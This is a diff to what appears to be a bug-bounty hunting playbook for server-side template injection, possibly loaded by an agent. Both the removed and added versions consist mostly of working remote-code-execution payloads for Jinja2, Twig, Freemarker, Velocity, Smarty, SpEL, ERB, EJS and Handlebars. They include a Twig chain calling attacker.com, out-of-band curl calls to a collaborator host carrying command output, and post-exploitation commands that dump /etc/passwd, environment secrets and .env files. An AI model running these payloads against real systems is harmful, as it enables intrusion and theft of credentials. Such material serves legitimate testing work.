@@ -1,193 +1,114 @@
-# Hunt: Server-Side Template Injection (SSTI)
+# Server-Side Template Injection (SSTI)
 
-## Overview
+## Trigger
+Load when target accepts user input that might be rendered by a template engine — name fields, email subjects, PDF generators, preview features, custom report templates, error messages that echo input.
 
-SSTI occurs when user input is embedded directly into a template before rendering. Can escalate to full RCE.
-
-## Detection: Identify Template Engine
-
-### Step 1: Canary Input
-Test all user-controlled inputs that appear reflected in the response:
-
+## Phase 1 — Detection
 ```
-{{7*7}}          → 49?
-${7*7}           → 49?
-<%= 7*7 %>       → 49?
-#{7*7}           → 49?
-{{7*'7'}}        → 7777777? (Jinja2) or 49? (Twig)
+# Universal polyglot — triggers in Jinja2, Twig, Freemarker, Mako, Smarty, Velocity
+{{7*7}}          → 49 (Jinja2 / Twig)
+${7*7}           → 49 (Freemarker / Velocity)
+#{7*7}           → 49 (Ruby ERB / Mako)
+<%= 7*7 %>       → 49 (ERB)
+*{7*7}           → 49 (Spring SpEL)
+{{7*'7'}}        → 7777777 (Jinja2 → 49 for Twig → fingerprints engine)
 ```
 
-### Step 2: Engine Identification Decision Tree
-
+## Phase 2 — Engine Fingerprinting
 ```
-Input: a{*comment*}b
-  → aMORPHb? → Smarty (PHP)
-  → error?
+# Jinja2 / Python
+{{config}}                           → dumps Flask/Django config
+{{config.items()}}
+{{''.__class__.__mro__}}             → Python MRO visible
 
-Input: {{7*'7'}}
-  → 7777777? → Jinja2 (Python)
-  → 49? → Twig (PHP)
+# Twig / PHP
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+{{_self.env.getFilter("id")}}
 
-Input: ${7*7}
-  → 49? → Java-based (FreeMarker, Pebble, Velocity, Groovy)
-
-Input: <%= 7*7 %>
-  → 49? → ERB (Ruby) or EJS (Node.js)
-```
-
-## Engine-Specific RCE Payloads
-
-### Jinja2 (Python / Flask / Django)
-
-```python
-# MRO traversal to subprocess
-{{''.__class__.__mro__[1].__subclasses__()}}
-
-# Find class index for subprocess.Popen
-# Iterate until you find it, then:
-{{''.__class__.__mro__[1].__subclasses__()[N]('id',shell=True,stdout=-1).communicate()}}
-
-# Cleaner via config (Flask only)
-{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
-
-# Via request object
-{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
-
-# Shorter via lipsum (Flask)
-{{lipsum.__globals__['os'].popen('id').read()}}
-
-# Via cycler
-{{cycler.__init__.__globals__.os.popen('id').read()}}
-```
-
-**Jinja2 Filter Bypass (sandbox escape)**
-```python
-# If underscores blocked:
-{{request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fbuiltins\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
-```
-
-### Twig (PHP)
-
-```php
-{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
-
-// Alternative
-{{['id']|filter('system')}}
-
-// Via source code
-{{_self.env.setCache("ftp://attacker.com/exploit")}}{{_self.env.loadTemplate("shell")}}
-```
-
-### FreeMarker (Java)
-
-```java
-<#assign ex="freemarker.template.utility.Execute"?new()>
-${ex("id")}
-
-// Alternative
-<#assign classLoader=object?api.class.protectionDomain.classLoader>
-<#assign clazz=classLoader.loadClass("ClassThatShouldNotBeAccessible")>
-```
-
-### Pebble (Java)
-
-```java
-{% set cmd = 'id' %}
-{% set bytes = (1).TYPE.forName('java.lang.Runtime').methods[6].invoke((1).TYPE.forName('java.lang.Runtime').methods[7].invoke(null),cmd.split(' ')) %}
-
-// Alternative
-{{'freemarker.template.utility.Execute'?new()('id')}}
-```
-
-### Velocity (Java)
-
-```java
-#set($str=$class.inspect("java.lang.String").type)
-#set($chr=$class.inspect("java.lang.Character").type)
-#set($ex=$class.inspect("java.lang.Runtime").type.getRuntime().exec("id"))
-$ex.waitFor()
-#set($out=$ex.getInputStream())
-#foreach($i in [1..$out.available()])$str.valueOf($chr.toChars($out.read()))#end
-```
-
-### Smarty (PHP)
-
-```php
-{php}echo `id`;{/php}
-
-// Smarty 3+
-{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['cmd']); ?>",self::clearConfig())}
-```
-
-### ERB (Ruby)
-
-```ruby
-<%= `id` %>
-<%= system("id") %>
-<%= IO.popen("id").read() %>
-```
-
-### EJS (Node.js)
-
-```javascript
-<%= process.mainModule.require('child_process').execSync('id') %>
-```
-
-### Handlebars (Node.js)
-
-```javascript
-{{#with "s" as |string|}}
-  {{#with "e"}}
-    {{#with split as |conslist|}}
-      {{this.pop}}
-      {{this.push (lookup string.sub "constructor")}}
-      {{this.pop}}
-      {{#with string.split as |codelist|}}
-        {{this.pop}}
-        {{this.push "return require('child_process').execSync('id').toString();"}}
-        {{this.pop}}
-        {{#each conslist}}
-          {{#with (string.sub.apply 0 codelist)}}
-            {{this}}
-          {{/with}}
-        {{/each}}
-      {{/with}}
-    {{/with}}
-  {{/with}}
-{{/with}}
-```
-
-## Finding SSTI in the Wild
-
-### Where to Look
-- User profile fields (name, bio, greeting message)
-- Email templates ("Hello {{name}}")
-- Custom report generation
-- Error messages containing user input
-- Document/PDF generators
-- Site customization (page title, footer text)
-- Notification templates
-
-### Fuzzing Approach
-```bash
-# SSTI fuzzing list
-{{7*7}}
+# Freemarker / Java
 ${7*7}
-<%= 7*7 %>
-#{7*7}
-*{7*7}
-{{7*'7'}}
-{{config}}
-{{settings}}
-{{self}}
-${class.getResource("/")}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+
+# Velocity / Java
+#set($x='')##
+#set($rt=$x.class.forName('java.lang.Runtime'))
+#set($chr=$x.class.forName('java.lang.Character'))
+#set($str=$x.class.forName('java.lang.String'))
+#set($ex=$rt.getRuntime().exec('id'))
+
+# Smarty / PHP
+{php}echo `id`;{/php}
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['cmd']); ?>",self::clearConfig())}
+
+# Mako / Python
+${''.__class__.__mro__[1].__subclasses__()}
 ```
 
-## Severity Calibration
+## Phase 3 — RCE Escalation
 
-| Scenario | Severity |
-|----------|----------|
-| Template expression evaluated (no exec yet) | Medium |
-| Any code execution (id, whoami) | Critical |
-| File read via SSTI | High-Critical |
-| Reverse shell established | Critical |
+### Jinja2 → RCE
+```python
+# Full chain via __subclasses__
+{{''.__class__.__mro__[2].__subclasses__()}}
+# Find index of subprocess.Popen or os._wrap_close
+
+# Compact RCE (Python 3)
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+
+# Sandbox bypass via lipsum
+{{lipsum.__globals__['os'].popen('id').read()}}
+```
+
+### Freemarker → RCE
+```
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+${product.getClass().forName("java.lang.Runtime").getMethod("exec","".class).invoke(product.getClass().forName("java.lang.Runtime").getMethod("getRuntime").invoke(null),"id")}
+```
+
+### SpEL → RCE (Spring)
+```
+*{T(java.lang.Runtime).getRuntime().exec('id')}
+*{T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec(T(java.lang.String).valueOf(new char[]{105,100})).getInputStream())}
+```
+
+## Phase 4 — Post-RCE Impact Proof
+```bash
+# Proof of execution (safe)
+id ; whoami ; hostname ; uname -a
+
+# Data exfil examples
+cat /etc/passwd
+env  # Leaks secrets, API keys, DB passwords
+cat /proc/self/environ
+find / -name "*.env" 2>/dev/null | head -10
+```
+
+## Phase 5 — Blind SSTI (No Output Reflected)
+```
+# Time-based detection
+{{''.__class__.__mro__[2].__subclasses__()[N].__init__.__globals__['os'].system('sleep 5')}}
+
+# Out-of-band via DNS
+{{cycler.__init__.__globals__.os.popen('curl http://BURP-COLLAB/`id`').read()}}
+${product.getClass().forName("java.net.URL").getConstructor("".class).newInstance("http://BURP-COLLAB/"+System.getProperty("user.name")).openConnection().connect()}
+```
+
+## Verification Gates
+1. Confirm math evaluation (`{{7*7}}`  → `49`)
+2. Fingerprint engine from response
+3. Execute `id` via engine-specific chain
+4. Confirm in report: exact injection point, engine, payload, output
+
+## Severity
+SSTI to RCE = **Critical** (CVSS 9.8+). Always escalate to full RCE proof if possible.
+
+## Common Injection Points
+- User profile name/bio fields
+- Email templates ("Hello {{name}}")  
+- PDF/invoice generation with user data
+- Custom report/dashboard names
+- Error pages that echo URL path or query params
+- Search queries shown in results header
+- Webhook/notification message templates
